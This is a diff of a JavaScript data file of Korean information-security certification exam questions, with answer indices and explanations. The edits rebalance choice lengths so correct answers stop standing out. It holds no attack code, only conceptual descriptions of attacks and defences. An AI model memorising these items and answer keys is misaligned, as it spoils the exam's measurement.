@@ -3811,7 +3811,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "Statement 사용 및 문자열 결합(+)",
         "X-Frame-Options 헤더 설정",
-        "PreparedStatement (파라미터화된 쿼리)",
+        "PreparedStatement",
         "HTML Entity 치환 라이브러리 적용",
         "클라이언트 자바스크립트 유효성 검증"
       ],
@@ -3860,11 +3860,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "CSRF(Cross-Site Request Forgery) 공격을 방어하기 위한 대책으로 가장 적절한 것은?",
       "choices": [
-        "서버의 응답에 Server 헤더 정보를 숨긴다.",
+        "서버 응답에서 Server 헤더 정보를 숨긴다.",
         "SSL/TLS 암호화 통신(HTTPS)만 단독으로 적용한다.",
-        "사용자의 입력 데이터에 SQL 예약어를 필터링한다.",
-        "클라이언트 화면에 비밀번호를 마스킹 처리한다.",
-        "요청마다 서버가 검증하는 예측 불가능한 난수형 CSRF 토큰(Token)을 발급 및 검증하고, SameSite 쿠키 속성을 적용한다."
+        "사용자 입력 데이터에서 SQL 예약어를 필터링한다.",
+        "클라이언트 화면에서 비밀번호를 마스킹 처리한다.",
+        "요청마다 예측 불가능한 CSRF 토큰을 검증하고 SameSite 쿠키를 적용한다"
       ],
       "answer": 5,
       "explanation": "CSRF는 인증된 피해자의 브라우저 권한을 이용해 비인가 요청을 발생시키는 공격이므로, 예측 불가능한 동적 CSRF 토큰 검증, 재인증 요구, SameSite=Strict/Lax 쿠키 적용이 핵심 대책입니다."
@@ -3932,7 +3932,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "Plug-In 방식",
         "하이브리드 방식",
         "KMS 방식",
-        "TDE (Transparent Data Encryption)"
+        "TDE"
       ],
       "answer": 5,
       "explanation": "TDE(투명한 데이터 암호화)는 DBMS 커널 수준에서 저장소(Datafile, Tablespace)를 암호화하므로 기존 응용프로그램의 소스코드나 SQL 쿼리를 수정할 필요가 없습니다."
@@ -3946,9 +3946,9 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "SSRF(Server-Side Request Forgery) 공격에 대한 설명으로 가장 올바른 것은?",
       "choices": [
         "사용자의 브라우저를 속여 의도하지 않은 금융 이체를 발생시키는 공격이다.",
-        "DB 쿼리의 참/거짓 응답 시간을 지연시키는 공격이다.",
+        "DB 쿼리의 참·거짓 응답 시간을 지연시키는 공격이다.",
         "클라이언트 화면에 투명한 iframe을 띄워 클릭을 유도하는 공격이다.",
-        "공격자가 서버 애플리케이션으로 하여금 공격자가 의도한 내부망 주소나 비인가된 외부 URL로 HTTP/TCP 요청을 보내도록 유도하여 내부 비공개 자원을 탈취하는 공격이다.",
+        "서버가 공격자가 의도한 내부망 주소나 외부 URL로 요청을 보내 내부 자원을 탈취하는 공격이다",
         "서버의 메모리 힙 공간을 조작하여 임의 코드를 실행하는 공격이다."
       ],
       "answer": 4,
@@ -4050,7 +4050,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "X.509 v3",
         "SCEP (Simple Certificate Enrollment Protocol)",
         "CMP (Certificate Management Protocol)",
-        "OCSP (Online Certificate Status Protocol)",
+        "OCSP (온라인 인증서 상태 확인)",
         "PKCS #11"
       ],
       "answer": 4,
@@ -4083,7 +4083,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "접근제어 행렬 (Access Control Matrix)",
         "벨-라파둘라 모델 (BLP)",
-        "만리장성 모델 (Chinese Wall / Brewer-Nash)",
+        "만리장성(Chinese Wall) 모델",
         "격자 모델 (Lattice Model)",
         "비바 모델 (Biba)"
       ],
@@ -4166,11 +4166,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "개인정보의 안전성 확보조치 기준에 따라 개인정보취급자가 개인정보처리시스템에 접속하여 개인정보를 처리한 접속기록의 최소 보관 기간에 대한 설명으로 올바른 것은?",
       "choices": [
-        "접속기록은 5년간 영구 보관해야 한다.",
+        "접속기록은 5년간 보관해야 한다고 본다.",
         "5만 명 미만 시스템은 접속기록을 보관할 의무가 면제된다.",
         "모든 시스템은 예외 없이 3년 이상 보관해야 한다.",
-        "최소 1년 이상 보관하되, 5만 명 이상의 정보주체에 관한 개인정보를 처리하거나 고유식별정보 또는 민감정보를 처리하는 시스템은 2년 이상 보관해야 한다.",
-        "접속기록은 최소 6개월 보관하면 충분하다."
+        "최소 1년, 5만명 이상·고유식별정보·민감정보 처리 시 2년 이상 보관",
+        "접속기록은 최소 6개월만 보관하면 충분하다."
       ],
       "answer": 4,
       "explanation": "안전성 확보조치 기준 제8조에 따라 접속기록은 기본 1년 이상 보관·관리해야 하며, 5만 명 이상 정보주체 개인정보 또는 고유식별정보/민감정보 처리 시스템은 최소 2년 이상 보관해야 합니다."
@@ -4185,7 +4185,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "48시간 이내",
         "24시간 이내",
-        "72시간 이내 (1천 명 이상 유출 시 즉시 신고)",
+        "72시간 이내",
         "14일 이내",
         "5일 이내"
       ],
@@ -4217,11 +4217,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "정보통신망법상 정보보호최고책임자(CISO)의 겸직 제한 규정이 적용되는 대기업의 기준으로 올바른 것은?",
       "choices": [
-        "자산총액 5조 원 이상이거나, 자산총액 5천억 원 이상이면서 정보보호관리체계(ISMS) 의무대상자인 기업",
-        "ISMS 인증을 자율 신청한 모든 중소기업",
-        "자본금 100억 원 이상인 코스닥 상장사",
-        "연간 매출액 1천억 원 이상인 모든 법인",
-        "직원 수 1,000명 이상인 모든 기업"
+        "자산총액 5조 원 이상 또는 5천억 원 이상 ISMS 의무대상 기업",
+        "ISMS 인증을 자율 신청한 모든 중소기업과 소상공인",
+        "자본금 100억 원 이상인 코스닥 상장사 전체",
+        "연간 매출액 1천억 원 이상인 모든 법인과 단체",
+        "직원 수 1,000명 이상인 모든 기업과 공공기관"
       ],
       "answer": 1,
       "explanation": "정보통신망법 제45조의3에 따라 자산총액 5조 원 이상인 정보통신서비스 제공자 또는 자산총액 5천억 원 이상이면서 ISMS 의무대상자인 기업의 CISO는 정보기술(CIO)이나 기타 임원 직무를 겸직할 수 없습니다."
@@ -4235,10 +4235,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "개인정보 보호법상 개인정보의 파기 의무에 따라 보유기간의 경과, 개인정보의 처리 목적 달성 등 개인정보가 불필요하게 되었을 때 파기해야 하는 기한으로 올바른 것은?",
       "choices": [
         "불필요하게 된 날로부터 14일 이내",
-        "해당 분기 종료일까지",
-        "불필요하게 된 날로부터 30일 이내",
+        "해당 분기의 종료일까지 보관",
+        "불필요하게 된 날부터 30일 이내",
         "불필요하게 된 날로부터 10일 이내",
-        "정당한 사유가 없는 한 불필요하게 된 날로부터 5일 이내"
+        "불필요하게 된 날부터 5일 이내"
       ],
       "answer": 5,
       "explanation": "개인정보 보호법 제21조 및 시행령 제16조에 따라 개인정보가 불필요하게 되었을 때에는 정당한 사유가 없는 한 그로부터 5일 이내에 영구 파기해야 합니다."
@@ -4270,8 +4270,8 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "전자서명은 법정에서 서면 증거로서의 효력을 상실하였다.",
         "금융기관용 공동인증서만 유일한 공적 효력을 인정받는다.",
-        "전자서명이라는 이유만으로 법적 효력이 부인되지 않으며, 당사자 간의 약정에 따른 전자서명은 서명·날인으로서의 효력을 가진다.",
-        "블록체인 기반의 전자서명만 법적 효력이 인정된다.",
+        "전자서명이라는 이유만으로 효력이 부인되지 않고, 약정에 따른 서명도 효력이 있다",
+        "블록체인 기반 전자서명만 법적 효력이 인정된다고 본다.",
         "정부가 인증한 단 1개의 전자서명만 법적 효력을 가진다."
       ],
       "answer": 3,
@@ -4302,11 +4302,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "클라우드 컴퓨팅 보안 가이드라인에 따라 클라우드 서비스 이용자(고객)와 공급자(CSP) 간의 보안 책임 분무 모델(Shared Responsibility Model)에 관한 설명으로 가장 올바른 것은?",
       "choices": [
-        "IaaS 환경에서 물리적 인프라와 하이퍼바이저 보안은 클라우드 사업자가 담당하고, 게스트 OS 패치 및 애플리케이션 보안은 이용자가 담당한다.",
-        "SaaS 환경에서는 고객이 서버 운영체제 패치와 하드웨어 암호화를 담당한다.",
-        "PaaS 환경에서는 고객이 네트워크 스위치와 물리적 데이터센터 경비를 담당한다.",
-        "모든 클라우드 모델에서 데이터 보안의 최종 책임은 전적으로 클라우드 서비스 공급자에게 귀속된다.",
-        "IaaS에서는 이용자가 하이퍼바이저 취약점을 직접 패치해야 한다."
+        "IaaS에서 물리 인프라와 하이퍼바이저는 사업자가, 게스트 OS 패치와 애플리케이션 보안은 이용자가 담당한다",
+        "물리적 보안은 이용자가 담당하고 애플리케이션 보안은 클라우드 사업자가 전담한다.",
+        "모든 보안 책임은 클라우드 사업자에게 있으며 이용자는 책임이 없다.",
+        "IaaS와 SaaS 모두 보안 책임 분담 비율이 동일하게 적용된다.",
+        "이용자는 데이터 암호화 책임만 지고 나머지는 모두 사업자가 부담한다."
       ],
       "answer": 1,
       "explanation": "IaaS(Infrastructure as a Service) 모델에서는 CSP가 물리 인프라, 전력, 네트워크, 가상화 하이퍼바이저를 책임지며, 고객은 가상머신 내의 게스트 OS, 방화벽 설정, 미들웨어, 애플리케이션, 데이터의 보안을 책임집니다."
@@ -4321,7 +4321,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "iptables",
         "Chroot",
-        "SELinux (Security-Enhanced Linux)",
+        "SELinux",
         "AppArmor",
         "PAM"
       ],
@@ -4356,7 +4356,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "SafeSEH",
         "ASLR",
         "Stack Shield",
-        "DEP / NX (Data Execution Prevention / Never eXecute)",
+        "DEP / NX",
         "Shadow Stack"
       ],
       "answer": 4,
@@ -4371,10 +4371,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "리눅스 시스템 로그 데몬(rsyslog)의 설정 파일(/etc/rsyslog.conf)에서 시설(Facility)과 심각도(Priority)에 따른 로그 처리 문법 중 'authpriv.* /var/log/secure'의 의미로 올바른 것은?",
       "choices": [
         "인증 실패 로그만 /var/log/secure에 기록한다.",
-        "개인 인증 및 보안 관련(authpriv) 모든 레벨(*)의 로그를 /var/log/secure 파일에 기록한다.",
+        "인증·보안 관련 모든 레벨 로그를 /var/log/secure에 기록",
         "커널 메시지만 /var/log/secure에 기록한다.",
-        "원격 로그 서버로만 전송한다.",
-        "모든 데몬의 오류 로그를 암호화하여 저장한다."
+        "원격 로그 서버로만 전송하고 로컬에는 남기지 않는다.",
+        "모든 데몬의 오류 로그를 암호화해 별도 저장한다."
       ],
       "answer": 2,
       "explanation": "authpriv는 SSH, su, sudo 등 개인 인증 및 보안 인가와 관련된 시설(Facility)이며, .*는 디버그부터 이머전시까지 모든 심각도 레벨의 메시지를 지정된 파일(/var/log/secure)에 저장하라는 의미입니다."
@@ -4406,9 +4406,9 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "HKEY_USERS\\.DEFAULT\\Control Panel",
         "HKEY_LOCAL_MACHINE\\System\\CurrentControlSet\\Services\\EventLog",
-        "HKEY_CLASSES_ROOT\\.exe",
+        "HKEY_CLASSES_ROOT\\.exe\\shell\\open\\command",
         "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-        "HKEY_CURRENT_CONFIG\\System"
+        "HKEY_CURRENT_CONFIG\\System\\CurrentControlSet\\Control"
       ],
       "answer": 4,
       "explanation": "윈도우에서 자동 실행되는 시작 프로그램 및 지속성(Persistence) 백도어는 주로 HKLM 및 HKCU의 Software\\Microsoft\\Windows\\CurrentVersion\\Run(또는 RunOnce) 키에 등록됩니다."
@@ -4438,11 +4438,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "포맷 스트링(Format String) 취약점이 발생하는 원인과 이를 이용한 공격에 대한 설명으로 가장 올바른 것은?",
       "choices": [
-        "입력 버퍼의 크기를 초과하여 리턴 주소를 직접 덮어쓰는 공격이다.",
-        "난수 생성기의 시드(seed) 값이 고정되어 발생하는 암호학적 취약점이다.",
-        "printf(buf)와 같이 서식 지정자 없이 사용자 입력을 출력 함수의 포맷 인자로 직접 전달할 때 발생하며, %x, %s로 메모리를 훔쳐보거나 %n으로 임의 주소에 값을 쓸 수 있다.",
-        "동적 할당된 힙 청크의 메타데이터(fd, bk 포인터)를 조작하는 공격이다.",
-        "커널 권한 상승을 위해 디바이스 드라이버의 IOCTL 인터페이스를 악용하는 공격이다."
+        "입력 버퍼의 크기를 초과하는 데이터를 넣어 리턴 주소를 직접 덮어쓰고 셸코드를 실행하는 공격이다.",
+        "난수 생성기의 시드(seed) 값이 고정되어 세션 토큰을 예측할 수 있게 되는 암호학적 취약점이다.",
+        "printf(buf)처럼 서식 지정자 없이 사용자 입력을 포맷 인자로 넘길 때 발생하며, %x·%s로 메모리 유출, %n으로 임의 쓰기가 가능하다",
+        "동적 할당된 힙 청크의 메타데이터(fd, bk 포인터)를 조작해 임의 주소에 값을 쓰는 공격이다.",
+        "커널 권한 상승을 위해 디바이스 드라이버의 IOCTL 인터페이스를 악용해 임의 코드를 실행하는 공격이다."
       ],
       "answer": 3,
       "explanation": "포맷 스트링 취약점은 프로그래머가 서식 문자열(%s 등)을 명시하지 않고 사용자 입력을 직접 printf(input) 형태로 전달할 때 발생하며, 공격자는 %x로 메모리를 유출하거나 %n 지시자로 지정된 메모리 주소에 기록된 바이트 수를 덮어쓸 수 있습니다."
@@ -4472,9 +4472,9 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "윈도우 운영체제의 BitLocker 기능과 같이 하드웨어 기반으로 암호화 키를 안전하게 보관하고 부팅 무결성을 검증하는 보안 전용 마이크로컨트롤러 칩셋은?",
       "choices": [
-        "Secure Boot",
-        "Intel SGX",
-        "UEFI",
+        "Secure Boot (부팅 무결성)",
+        "Intel SGX (보안 영역)",
+        "UEFI (통합 확장 펌웨어)",
         "TPM (Trusted Platform Module)",
         "HSM (Hardware Security Module)"
       ],
@@ -4506,7 +4506,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "스머프(Smurf) 공격과 프래글(Fraggle) 공격이 희생자 호스트를 증폭 공격하기 위해 악용하는 프로토콜의 조합으로 올바른 것은?",
       "choices": [
-        "Smurf: ICMP Echo Request, Fraggle: UDP (포트 7번 Echo / 포트 19번 Chargen)",
+        "Smurf: ICMP Echo Request, Fraggle: UDP",
         "Smurf: TCP SYN, Fraggle: ICMP",
         "Smurf: ARP, Fraggle: RARP",
         "Smurf: DNS, Fraggle: NTP",
@@ -4525,7 +4525,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "Boink Attack",
         "Bonk Attack",
-        "TearDrop Attack (티어드롭)",
+        "TearDrop Attack",
         "Ping of Death",
         "Land Attack"
       ],
@@ -4540,8 +4540,8 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "HTTP 프로토콜의 특성을 악용한 L7 DoS 공격 중 웹서버로 불완전한 HTTP 헤더(끝을 알리는 빈 줄 \\r\\n\\r\\n 미전송)를 전송하고 비정상적인 추가 헤더를 극도로 느리게 지속 전송하여 서버의 동시 연결 스레드를 고갈시키는 공격은?",
       "choices": [
-        "Slow HTTP Read DoS",
-        "Hulk DoS",
+        "Slow HTTP Read DoS (수신 지연)",
+        "Hulk DoS (대량 GET)",
         "Slowloris (Slow HTTP Header DoS)",
         "Slow HTTP POST (R.U.D.Y)",
         "HTTP GET Flooding"
@@ -4559,7 +4559,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "ISAKMP 단독",
         "SKEME",
-        "IKE (Internet Key Exchange)",
+        "IKE",
         "Diffie-Hellman 단독",
         "Oakley"
       ],
@@ -4574,7 +4574,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "NTP, DNS, SSDP, Memcached 서버와 같이 응답 크기가 요청 크기에 비해 수십 배에서 수만 배 이상 큰 비연결형(UDP) 서비스를 악용하여 표적 시스템에 대량의 트래픽을 집중시키는 DDoS 공격 유형은?",
       "choices": [
-        "DRDoS (Distributed Reflection DoS / 반사 증폭 공격)",
+        "DRDoS",
         "SYN Flooding",
         "TearDrop",
         "HTTP GET Flooding",
@@ -4608,10 +4608,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "다음 중 침입방지시스템(IPS)과 침입탐지시스템(IDS)의 가장 결정적인 차이점에 대한 설명으로 올바른 것은?",
       "choices": [
-        "IDS는 미러링(Out-of-Path) 방식으로 트래픽을 감시하여 침입 탐지 및 알람에 주력하고, IPS는 인라인(In-Line) 경로에 배치되어 탐지 즉시 패킷을 능동적으로 차단(Drop)한다.",
+        "IDS는 미러링으로 감시해 알람에 주력하고, IPS는 인라인에서 탐지 즉시 차단한다",
         "IDS는 시그니처 기반이고, IPS는 이상 탐지 기반이다.",
         "IDS는 하드웨어 장비이고, IPS는 소프트웨어 프로그램이다.",
-        "IPS는 암호화된 트래픽을 복호화하지 못한다.",
+        "IPS는 암호화된 트래픽을 복호화하지 못해 탐지가 불가능하다.",
         "IDS는 L7 트래픽만 보고, IPS는 L3 트래픽만 본다."
       ],
       "answer": 1,
@@ -4627,7 +4627,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "WireGuard",
         "PPTP",
-        "L2TP (Layer 2 Tunneling Protocol)",
+        "L2TP",
         "SSL VPN",
         "IPSec"
       ],
@@ -4676,7 +4676,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "웹 브라우저에서 실행될 수 있는 자바스크립트, CSS, 이미지 등의 신뢰할 수 있는 출처(Origin)를 서버가 HTTP 응답 헤더로 명시하여 XSS 공격 및 데이터 인젝션을 원천 차단하는 표준 보안 헤더는?",
       "choices": [
-        "Content-Security-Policy (CSP)",
+        "Content-Security-Policy",
         "Referrer-Policy",
         "X-XSS-Protection",
         "Permissions-Policy",
@@ -4697,7 +4697,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "Access-Control-Allow-Credentials: true",
         "Content-Type: text/html",
         "X-Content-Type-Options: nosniff",
-        "X-Frame-Options: DENY (또는 SAMEORIGIN)"
+        "X-Frame-Options: DENY"
       ],
       "answer": 5,
       "explanation": "X-Frame-Options 헤더를 DENY(어디서도 프레임 삽입 불가) 또는 SAMEORIGIN(동일 출처에서만 허용)으로 지정하면 투명한 iframe을 이용한 클릭재킹을 방어할 수 있습니다."
@@ -4711,10 +4711,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "서버 측 템플릿 엔진(Jinja2, Thymeleaf, Freemarker 등)에 사용자의 악의적인 입력값이 검증 없이 전달되어 서버 측에서 임의 파이썬/자바 코드가 원격으로 실행되는 취약점은?",
       "choices": [
         "IDOR (Insecure Direct Object Reference)",
-        "Open Redirect",
+        "Open Redirect (오픈 리다이렉트)",
         "SSTI (Server-Side Template Injection)",
-        "XSS",
-        "CSRF"
+        "XSS (크로스사이트 스크립팅)",
+        "CSRF (사이트 간 요청 위조)"
       ],
       "answer": 3,
       "explanation": "SSTI(서버 사이드 템플릿 인젝션)는 {{7*7}}과 같은 템플릿 표현식이 서버 측에서 평가되어 최종적으로 원격 코드 실행(RCE)으로 이어지는 고위험 취약점입니다."
@@ -4727,10 +4727,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "자바(Java) 시큐어코딩에서 파일 다운로드 취약점(경로 조작 / Directory Traversal)을 방어하기 위해 사용하는 안전한 경로 정규화 및 검증 메서드는?",
       "choices": [
-        "String.replace(\"../\", \"\") 1회 치환",
-        "File.getCanonicalPath() 및 허용된 루트 디렉토리 시작(startsWith) 검증",
-        "File.getName()만 확인",
-        "URLEncoder.encode()",
+        "String.replace(\"../\", \"\")를 1회 치환하는 방식",
+        "File.getCanonicalPath()와 허용 루트 startsWith 검증",
+        "File.getName()으로 파일명만 확인",
+        "URLEncoder.encode()로 인코딩만 수행",
         "File.getAbsolutePath() 단독 사용"
       ],
       "answer": 2,
@@ -4761,7 +4761,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "웹 세션 하이재킹(Session Hijacking) 공격 중 공격자가 사전에 발급받은 세션 ID를 희생자에게 주입한 후, 희생자가 해당 세션 ID로 로그인하면 공격자가 그 세션 권한을 획득하는 공격은?",
       "choices": [
-        "Session Fixation (세션 고정 공격)",
+        "Session Fixation",
         "Session Prediction",
         "Cross-Site Scripting",
         "Session Sniffing",
@@ -4798,7 +4798,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "SPF",
         "POP3",
         "IMAP4",
-        "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
+        "S/MIME",
         "SMTP"
       ],
       "answer": 4,
@@ -4865,7 +4865,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "ECB 모드",
         "CFB 모드",
-        "CTR (Counter) 모드",
+        "CTR 모드",
         "CBC 모드",
         "OFB 모드"
       ],
@@ -4881,10 +4881,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "비바(Biba) 무결성 모델의 두 가지 핵심 접근 통제 원칙으로 올바르게 짝지어진 것은?",
       "choices": [
         "단순 보안 규칙(No Read Up) / *-보안 규칙(No Write Down)",
-        "No Read Up / No Write Up",
-        "자유로운 읽기 / 엄격한 쓰기 통제",
-        "단순 무결성 규칙(No Read Down) / *-무결성 규칙(No Write Up)",
-        "No Read Down / No Write Down"
+        "No Read Up / No Write Up (기밀성 규칙)",
+        "자유로운 읽기 허용 / 엄격한 쓰기 통제",
+        "단순 무결성(No Read Down) / *-무결성(No Write Up)",
+        "No Read Down / No Write Down (모두 금지)"
       ],
       "answer": 4,
       "explanation": "비바(Biba) 모델은 무결성을 보호하기 위해 설계되었으며, 하위 무결성 등급의 데이터를 읽을 수 없고(No Read Down, 오염 방지), 상위 무결성 등급으로 데이터를 쓸 수 없는(No Write Up) 규칙을 적용합니다."
@@ -4898,10 +4898,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "접근 통제 보안 정책 중 중앙 관리자가 시스템의 모든 자원과 사용자에 대해 사전에 정의된 규칙(Rule)이나 역할(Role)에 따라 일괄적으로 접근 권한을 결정하며, 개별 소유자가 권한을 변경할 수 없는 정책은?",
       "choices": [
         "신원 기반 접근 통제 (IBAC)",
-        "사용자 정의 접근 통제",
-        "임의적 접근 통제 (DAC)",
-        "접근 제어 목록 (ACL 단독)",
-        "강제적 접근 통제 (MAC / Mandatory Access Control)"
+        "사용자 정의 접근 통제 (UDAC)",
+        "임의적 접근 통제 (DAC, 소유자 결정)",
+        "접근 제어 목록 (ACL 단독으로 운영)",
+        "강제적 접근 통제 (MAC)"
       ],
       "answer": 5,
       "explanation": "강제적 접근 통제(MAC)는 보안 레이블과 관리자 보안 정책에 의해 시스템이 접근을 강제하며, 파일 소유자라 할지라도 임의로 접근 권한을 부여하거나 변경할 수 없습니다."
@@ -4931,9 +4931,9 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "공개키 기반 구조(PKI)에서 사용자에게 인증서를 발급하고 서명하는 주체(CA)와, 사용자의 신원을 직접 확인하고 인증서 발급 신청을 접수받아 CA에 전달하는 등록 주체(RA)의 역할 분담으로 올바른 것은?",
       "choices": [
-        "CA는 웹 브라우저이고, RA는 DNS 서버이다.",
+        "CA는 웹 브라우저이고, RA는 DNS 서버라고 보아야 한다.",
         "사용자는 항상 CA와만 직접 통신하며 RA는 감사업무만 수행한다.",
-        "CA는 인증서 발행 및 폐기(서명)를 담당하고, RA는 사용자의 대면 신원 확인 및 등록 심사를 담당한다.",
+        "CA는 인증서 발행·폐기를, RA는 대면 신원 확인과 등록 심사를 담당한다",
         "RA가 인증서의 개인키를 직접 생성하여 보관한다.",
         "인증서 폐기 목록(CRL)은 RA가 직접 서명하여 배포한다."
       ],
@@ -4984,7 +4984,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "DES-Crypt",
         "SHA-1 단독",
-        "PBKDF2 (PKCS #5 v2.0)",
+        "PBKDF2",
         "CRC32",
         "MD5 단독"
       ],
@@ -5019,7 +5019,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "공개키(RSA)로 암호화하여 저장해야 한다.",
         "클라이언트에서 마스킹만 적용하면 된다.",
         "평문으로 저장하되 접근 권한만 차단하면 된다.",
-        "복호화되지 않는 일방향 암호화(해시 함수 + 솔트)를 적용하여 저장해야 한다.",
+        "일방향 암호화(해시+솔트)를 적용해 저장한다.",
         "양방향 대칭키(AES)로 암호화해야 한다."
       ],
       "answer": 4,
@@ -5033,11 +5033,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "개인정보 보호법상 개인정보 영향평가(PIA)를 의무적으로 수행해야 하는 대상 기준으로 올바른 것은?",
       "choices": [
-        "모든 민간 기업",
-        "50만 명 이상의 고유식별정보 또는 민감정보를 처리하거나, 500만 명 이상의 정보주체 개인정보를 구축·운용하는 공공기관",
-        "연 매출 100억 원 이상 기업",
-        "상장된 모든 금융기관",
-        "직원 수 50인 이상인 모든 공공기관"
+        "개인정보를 처리하는 모든 민간 기업과 공공기관",
+        "50만명 이상 고유식별정보·민감정보 또는 500만명 이상 처리 기관",
+        "연 매출 100억 원 이상인 모든 기업과 단체",
+        "상장된 모든 금융기관과 보험사·증권사 전체",
+        "직원 수 50인 이상인 모든 공공기관과 지자체"
       ],
       "answer": 2,
       "explanation": "개인정보 영향평가는 공공기관을 대상으로 의무화되어 있으며, 50만 명 이상의 민감정보/고유식별정보 처리 시스템 또는 500만 명 이상의 개인정보 연계·구축 시스템 등이 법정 의무 대상입니다."
@@ -5050,7 +5050,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "정보통신망법상 침해사고가 발생한 정보통신서비스 제공자가 과학기술정보통신부장관 또는 한국인터넷진흥원(KISA)에 신고해야 하는 기한으로 올바른 것은?",
       "choices": [
-        "침해사고 발생을 안 때 즉시 (24시간 이내)",
+        "침해사고 발생을 안 때 즉시",
         "5일 이내",
         "10일 이내",
         "해당 월말까지",
@@ -5067,11 +5067,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "전자금융거래법상 전자금융사고(해킹, 전산장애 등)로 인해 이용자에게 손해가 발생한 경우 금융회사 또는 전자금융업자의 배상 책임에 관한 원칙으로 올바른 것은?",
       "choices": [
-        "모든 사고는 국가가 전액 배상한다.",
-        "배상 한도는 1인당 100만 원으로 제한된다.",
-        "금융회사는 일체 면책된다.",
-        "금융회사 등은 원칙적으로 무과실 책임을 부담하며, 이용자의 고의나 중대한 과실이 입증된 경우에만 책임의 전부 또는 일부를 면할 수 있다.",
-        "이용자가 금융회사의 고의를 직접 입증해야만 배상받을 수 있다."
+        "모든 사고는 국가가 전액 배상한다고 보아야 한다.",
+        "배상 한도는 1인당 100만 원으로 제한된다고 본다.",
+        "금융회사는 어떤 경우에도 일체 면책된다고 본다.",
+        "금융회사는 원칙적으로 무과실 책임을 지고, 이용자의 고의·중과실이 입증될 때만 면책",
+        "이용자가 금융회사의 고의를 직접 입증해야만 배상받을 수 있다고 본다."
       ],
       "answer": 4,
       "explanation": "전자금융거래법 제9조에 따라 금융회사 및 전자금융업자는 무과실 손해배상 책임을 지며, 이용자에게 고의나 중과실(비밀번호 누설 등)이 있음을 금융회사가 직접 입증하지 못하면 책임을 면할 수 없습니다."
@@ -5084,11 +5084,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "ISMS-P 인증 제도에서 인증의 유효기간과 매년 받아야 하는 사후 심사에 대한 설명으로 올바른 것은?",
       "choices": [
-        "유효기간은 5년이며 사후심사는 생략된다.",
+        "유효기간은 5년이며 사후심사는 생략된다고 본다.",
         "유효기간은 2년이며 사후심사는 격년으로 받는다.",
-        "유효기간은 영구적이며 결함 발견 시에만 심사한다.",
+        "유효기간은 영구적이며 결함 발견 시에만 심사한다고 본다.",
         "유효기간은 1년이며, 매년 최초심사를 재수행한다.",
-        "인증 유효기간은 3년이며, 유효기간 중 매년 1회 이상 사후심사를 받아야 한다."
+        "인증 유효기간은 3년이며, 매년 1회 이상 사후심사를 받아야 한다."
       ],
       "answer": 5,
       "explanation": "ISMS 및 ISMS-P 인증의 유효기간은 발급일로부터 3년이며, 인증 취득 기업은 인증 유효성을 지속적으로 유지하기 위해 매년 1회 이상 사후심사를 받아야 합니다."
@@ -5101,11 +5101,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "개인정보 보호법상 정보주체의 동의 획득 시 14세 미만 아동의 개인정보를 처리하기 위해 법정대리인의 동의를 받아야 하는 최소 정보는?",
       "choices": [
-        "법정대리인의 성명, 연락처 등 동의를 받기 위해 필요한 최소한의 정보",
-        "법정대리인의 직장 주소 및 연봉 정보",
-        "가족관계증명서 원본 제출 필수",
